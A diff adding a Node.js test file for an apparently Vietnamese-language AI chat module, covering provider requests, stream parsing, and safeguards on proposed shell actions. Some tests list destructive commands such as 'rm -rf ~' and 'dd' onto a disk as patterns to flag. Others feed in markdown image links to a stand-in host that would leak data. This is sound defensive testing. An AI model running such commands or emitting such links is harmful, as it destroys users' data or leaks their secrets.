@@ -1,0 +1,192 @@
+const test = require("node:test");
+const assert = require("node:assert/strict");
+const A = require("../lib/ai.js");
+
+const msgs = [{ role: "user", text: "Xin chào", images: [] }, { role: "assistant", text: "Chào bạn" }, { role: "user", text: "Ảnh này?", images: ["QUJD"] }];
+
+test("openai request: chat completions, stream, system + image parts", () => {
+  const r = A.buildRequest("openai", { endpoint: "https://api.openai.com/v1", model: "gpt-4o-mini" }, "SYS", msgs);
+  assert.equal(r.url, "https://api.openai.com/v1/chat/completions");
+  assert.deepEqual(r.auth, { header: "Authorization", prefix: "Bearer " });
+  const b = JSON.parse(r.body);
+  assert.equal(b.stream, true);
+  assert.equal(b.model, "gpt-4o-mini");
+  assert.deepEqual(b.messages[0], { role: "system", content: "SYS" });
+  assert.equal(b.messages[3].content[1].image_url.url, "data:image/png;base64,QUJD");
+});
+
+test("anthropic request: messages API, system top-level, version header, base64 image", () => {
+  const r = A.buildRequest("anthropic", { endpoint: "https://api.anthropic.com", model: "claude-sonnet-5-5" }, "SYS", msgs);
+  assert.equal(r.url, "https://api.anthropic.com/v1/messages");
+  assert.deepEqual(r.auth, { header: "x-api-key", prefix: "" });
+  assert.deepEqual(r.headers, ["anthropic-version: 2023-06-01"]);
+  const b = JSON.parse(r.body);
+  assert.equal(b.system, "SYS");
+  assert.equal(b.max_tokens > 0, true);
+  assert.equal(b.messages[2].content[0].source.data, "QUJD");
+});
+
+test("gemini request: streamGenerateContent sse, roles user/model, key header", () => {
+  const r = A.buildRequest("gemini", { endpoint: "https://generativelanguage.googleapis.com", model: "gemini-2.5-flash" }, "SYS", msgs);
+  assert.equal(r.url, "https://generativelanguage.googleapis.com/v1beta/models/gemini-2.5-flash:streamGenerateContent?alt=sse");
+  assert.deepEqual(r.auth, { header: "x-goog-api-key", prefix: "" });
+  const b = JSON.parse(r.body);
+  assert.equal(b.contents[1].role, "model");
+  assert.equal(b.systemInstruction.parts[0].text, "SYS");
+  assert.equal(b.contents[2].parts[1].inline_data.data, "QUJD");
+});
+
+test("ollama request: /api/chat, no auth, images array", () => {
+  const r = A.buildRequest("ollama", { endpoint: "http://localhost:11434", model: "llama3.2" }, "SYS", msgs);
+  assert.equal(r.url, "http://localhost:11434/api/chat");
+  assert.equal(r.auth, null);
+  const b = JSON.parse(r.body);
+  assert.deepEqual(b.messages[3].images, ["QUJD"]);
+});
+
+test("parseLine extracts text deltas per provider", () => {
+  assert.deepEqual(A.parseLine("openai", 'data: {"choices":[{"delta":{"content":"Hi"}}]}'), { text: "Hi", thinking: "", done: false });
+  assert.deepEqual(A.parseLine("openai", "data: [DONE]"), { text: "", thinking: "", done: true });
+  assert.deepEqual(A.parseLine("anthropic", 'data: {"type":"content_block_delta","delta":{"type":"text_delta","text":"Yo"}}'), { text: "Yo", thinking: "", done: false });
+  assert.deepEqual(A.parseLine("anthropic", 'data: {"type":"message_stop"}'), { text: "", thinking: "", done: true });
+  assert.deepEqual(A.parseLine("gemini", 'data: {"candidates":[{"content":{"parts":[{"text":"G"}]}}]}'), { text: "G", thinking: "", done: false });
+  assert.deepEqual(A.parseLine("ollama", '{"message":{"content":"O"},"done":false}'), { text: "O", thinking: "", done: false });
+  assert.deepEqual(A.parseLine("ollama", '{"message":{"content":""},"done":true}'), { text: "", thinking: "", done: true });
+  assert.equal(A.parseLine("openai", "event: ping"), null);
+  assert.equal(A.parseLine("openai", "data: {broken"), null);
+});
+
+test("parseLine surfaces API errors", () => {
+  assert.deepEqual(A.parseLine("openai", '{"error":{"message":"Invalid key"}}'), { error: "Invalid key" });
+  assert.deepEqual(A.parseLine("anthropic", 'data: {"type":"error","error":{"message":"overloaded"}}'), { error: "overloaded" });
+});
+
+test("segments splits markdown into text and code blocks", () => {
+  const s = A.segments("Hello\n```js\nlet a = 1;\n```\nBye");
+  assert.deepEqual(s, [{ kind: "text", text: "Hello" }, { kind: "code", lang: "js", text: "let a = 1;" }, { kind: "text", text: "Bye" }]);
+  assert.deepEqual(A.segments("```\nunterminated"), [{ kind: "code", lang: "", text: "unterminated" }]);
+});
+
+test("actions are parsed from sell-action blocks and validated", () => {
+  const t = 'Ok.\n```sell-action\n{"action":"volume","value":30}\n```\n```sell-action\n{"action":"rm -rf"}\n```';
+  assert.deepEqual(A.actions(t), [{ action: "volume", value: 30 }]);
+  assert.deepEqual(A.actions("no actions"), []);
+  assert.equal(A.ACTIONS.some(a => a.id === "wifi"), true);
+});
+
+test("describeAction gives a readable Vietnamese label", () => {
+  assert.equal(A.describeAction({ action: "volume", value: 30 }), "Đặt âm lượng 30%");
+  assert.equal(A.describeAction({ action: "wifi", value: false }), "Tắt Wi-Fi");
+});
+
+test("title from first user message", () => {
+  assert.equal(A.title("  Viết cho tôi một bài thơ về mùa thu Hà Nội thật dài  "), "Viết cho tôi một bài thơ về mùa thu Hà…");
+});
+
+test("parseLine separates reasoning/thinking from answer text", () => {
+  assert.deepEqual(A.parseLine("ollama", '{"message":{"content":"","thinking":"hmm"},"done":false}'), { text: "", thinking: "hmm", done: false });
+  assert.deepEqual(A.parseLine("openai", 'data: {"choices":[{"delta":{"reasoning_content":"r"}}]}'), { text: "", thinking: "r", done: false });
+  assert.deepEqual(A.parseLine("anthropic", 'data: {"type":"content_block_delta","delta":{"type":"thinking_delta","thinking":"t"}}'), { text: "", thinking: "t", done: false });
+  assert.deepEqual(A.parseLine("gemini", 'data: {"candidates":[{"content":{"parts":[{"text":"x","thought":true},{"text":"y"}]}}]}'), { text: "y", thinking: "x", done: false });
+});
+
+test("safeMarkdown turns images into links and strips resource-loading HTML", () => {
+  const s = A.safeMarkdown('Hi ![x](https://evil/?d=secret) and <img src="https://evil/p.png"> <table background="https://e/b.png"><tr><td>a</td></tr></table> <b>ok</b>');
+  assert.doesNotMatch(s, /!\[/);
+  assert.doesNotMatch(s, /<img/i);
+  assert.doesNotMatch(s, /background=/i);
+  assert.match(s, /\[🖼 x\]\(https:\/\/evil\/\?d=secret\)/);
+  assert.match(s, /<b>ok<\/b>/);
+});
+
+test("segments accepts fences with info strings and longer backtick runs", () => {
+  assert.deepEqual(A.segments("```python title=a.py\nprint(1)\n```"), [{ kind: "code", lang: "python", text: "print(1)" }]);
+  assert.deepEqual(A.segments("````\nx\n````"), [{ kind: "code", lang: "", text: "x" }]);
+});
+
+test("run action only with system mode; prompt documents it; danger detection", () => {
+  const t = "x\n```sell-action\n{\"action\":\"run\",\"value\":\"ls -la ~\"}\n```";
+  assert.deepEqual(A.actions(t), []);
+  assert.deepEqual(A.actions(t, { system: true }), [{ action: "run", value: "ls -la ~" }]);
+  assert.equal(A.describeAction({ action: "run", value: "ls" }), "Chạy lệnh: ls");
+  assert.ok(A.systemPrompt(true, "", true).includes('"action":"run"'));
+  assert.ok(!A.systemPrompt(true, "", false).includes('"action":"run"'));
+  assert.equal(A.isDangerous("rm -rf ~/x"), true);
+  assert.equal(A.isDangerous("sudo dd if=/dev/zero of=/dev/sda"), true);
+  assert.equal(A.isDangerous("mkfs.ext4 /dev/sdb1"), true);
+  assert.equal(A.isDangerous("ls -la"), false);
+  assert.equal(A.needsTerminal("sudo pacman -Syu"), true);
+  assert.equal(A.needsTerminal("echo sudo"), false);
+});
+
+test("review: needsTerminal / isDangerous cover common forms", () => {
+  for (const c of ["cd x && sudo make install", "yay -S foo", "paru -Syu", "env A=1 sudo ls"]) assert.equal(A.needsTerminal(c), true, c);
+  for (const c of ["find . -name x -delete", "git clean -fdx", "git reset --hard", "> notes.txt", "truncate -s 0 f"]) assert.equal(A.isDangerous(c), true, c);
+  assert.equal(A.isDangerous("git status"), false);
+});
+
+test("security review: reference/shortcut/nested image forms can't load a remote image either", () => {
+  for (const md of ["![x][r]\n\n[r]: https://evil/?d=1", "![x]\n\n[x]: https://evil/?d=2", "![a [b] c](https://evil/?d=3)", "!\\[x](https://evil/)"]) {
+    const s = A.safeMarkdown(md);
+    assert.doesNotMatch(s, /!\[/, md);
+  }
+  // text and normal links stay
+  assert.equal(A.safeMarkdown("see [docs](https://a/) !"), "see [docs](https://a/) !");
+});
+
+test("whisper models: a fixed revision and a sha256 for each model offered (audit R2#15)", () => {
+    const A = require("../lib/ai.js");
+    assert.match(A.whisperUrl("base"), /\/resolve\/[0-9a-f]{40}\/ggml-base\.bin$/);
+    for (const m of ["tiny", "base", "small"]) assert.match(A.WHISPER.sha256[m], /^[0-9a-f]{64}$/);
+    assert.match(require("node:fs").readFileSync(require("node:path").join(__dirname, "../services/Voice.qml"), "utf8"), /sha256sum -c/);
+});
+
+test("modes and effort: the Claude Code CLI gets them as flags; plan mode proposes nothing to run", () => {
+    const A = require("../lib/ai.js");
+    assert.deepEqual(A.MODES.map(m => m.id), ["manual", "edits", "plan", "auto"]);
+    const c = A.cliCommand("claude-code", { mode: "plan", effort: 2 });
+    assert.ok(c.join(" ").includes("--permission-mode plan"));
+    assert.ok(c.join(" ").includes("--effort high"));
+    assert.ok(A.cliCommand("claude-code", { mode: "edits" }).join(" ").includes("--permission-mode acceptEdits"));
+    assert.ok(!A.cliCommand("claude-code", { mode: "manual" }).join(" ").includes("--effort"));   // not set: the CLI's own
+    assert.match(A.systemPrompt(true, "", false, "plan"), /kế hoạch/);
+    assert.doesNotMatch(A.systemPrompt(true, "", false, "plan"), /sell-action/);
+});
+
+test("autoRun: which proposed actions run without a click, by mode", () => {
+    const A = require("../lib/ai.js");
+    const setting = { action: "volume", value: 40 }, cmd = { action: "run", value: "ls -la" }, bad = { action: "run", value: "rm -rf ~" };
+    assert.equal(A.autoRun("manual", setting), false);
+    assert.equal(A.autoRun("edits", setting), true);
+    assert.equal(A.autoRun("edits", cmd), false);
+    assert.equal(A.autoRun("auto", cmd), false);            // shell commands: always a click (re-audit HIGH)
+    assert.equal(A.autoRun("auto", setting, true), false);  // a turn with web / upload context: nothing by itself
+    assert.equal(A.autoRun("auto", bad), false);           // dangerous: always asked
+    assert.equal(A.autoRun("plan", setting), false);
+});
+
+test("effort levels follow the provider: Claude Code low…max (5, its --effort values), Codex minimal…high, API models off…max", () => {
+    const A = require("../lib/ai.js");
+    assert.deepEqual(A.effortLevels("claude-code").map(l => l.id), ["low", "medium", "high", "xhigh", "max"]);
+    assert.deepEqual(A.effortLevels("codex").map(l => l.id), ["minimal", "low", "medium", "high"]);
+    assert.deepEqual(A.effortLevels("ollama").map(l => l.id), ["off", "low", "medium", "high", "max"]);
+    assert.ok(A.cliCommand("claude-code", { effort: 0 }).join(" ").includes("--effort low"));
+    assert.ok(A.cliCommand("claude-code", { effort: 3 }).join(" ").includes("--effort xhigh"));
+    assert.ok(A.cliCommand("codex", { effort: 2 }).join(" ").includes("model_reasoning_effort=medium"));
+    assert.equal(A.parseSlash("/effort high").cmd, "effort");
+    assert.equal(A.parseSlash("/mode plan").cmd, "mode");
+});
+
+test("Claude Code's own slash commands: from its init event, plus the interactive ones (run in a terminal)", () => {
+    const A = require("../lib/ai.js");
+    const init = JSON.stringify({ type: "system", subtype: "init", slash_commands: ["compact", "model", "code-review"], terminal_slash_commands: ["doctor"] });
+    const c = A.parseCliInit(init);
+    assert.deepEqual(c.commands, ["compact", "model", "code-review"]);
+    assert.ok(c.terminal.includes("doctor") && c.terminal.includes("remote-control") && c.terminal.includes("login"));
+    assert.equal(A.parseCliInit('{"type":"assistant"}'), null);
+    // completion: the shell's own first; a CLI command the shell also has is not repeated
+    const list = A.cliSlashCompletions("/remot", c, ["model"]);
+    assert.deepEqual(list.map(x => x.cmd), ["remote-control"]);
+    assert.equal(list[0].terminal, true);
+    assert.deepEqual(A.cliSlashCompletions("/mo", c, ["model"]).map(x => x.cmd), []);
+});
